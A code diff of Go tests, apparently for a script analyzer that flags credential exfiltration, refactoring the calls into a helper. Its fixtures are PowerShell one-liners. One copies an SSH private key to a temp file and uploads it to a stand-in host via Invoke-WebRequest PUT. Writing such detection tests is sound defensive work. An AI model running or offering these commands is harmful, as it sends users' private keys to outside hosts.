@@ -126,7 +126,7 @@ func TestNoFalseStaging(t *testing.T) {
 func TestPowerShellStaging(t *testing.T) {
 	a := mustAnalyzer(t)
 
-	rep := a.Analyze(analysis.LangPowerShell, `Copy-Item C:\Users\me\.ssh\id_rsa C:\temp\k; Invoke-WebRequest -Uri http://a.example -Method Put -InFile C:\temp\k`)
+	rep := analyzePS(t, a, `Copy-Item C:\Users\me\.ssh\id_rsa C:\temp\k; Invoke-WebRequest -Uri http://a.example -Method Put -InFile C:\temp\k`)
 	if len(rep.Score.ExfilPairs) == 0 {
 		t.Fatalf("no exfiltration pair for a staged credential (effects=%v score=%+v)", rep.Effects, rep.Score)
 	}
@@ -135,7 +135,7 @@ func TestPowerShellStaging(t *testing.T) {
 	}
 
 	// Precision: a staged non-credential file forms no pair.
-	rep = a.Analyze(analysis.LangPowerShell, `Copy-Item C:\Users\me\notes.txt C:\temp\k; Invoke-WebRequest -Uri http://a.example -Method Put -InFile C:\temp\k`)
+	rep = analyzePS(t, a, `Copy-Item C:\Users\me\notes.txt C:\temp\k; Invoke-WebRequest -Uri http://a.example -Method Put -InFile C:\temp\k`)
 	if len(rep.Score.ExfilPairs) != 0 {
 		t.Errorf("non-credential staging produced %d pairs, want 0 (effects=%v)", len(rep.Score.ExfilPairs), rep.Effects)
 	}
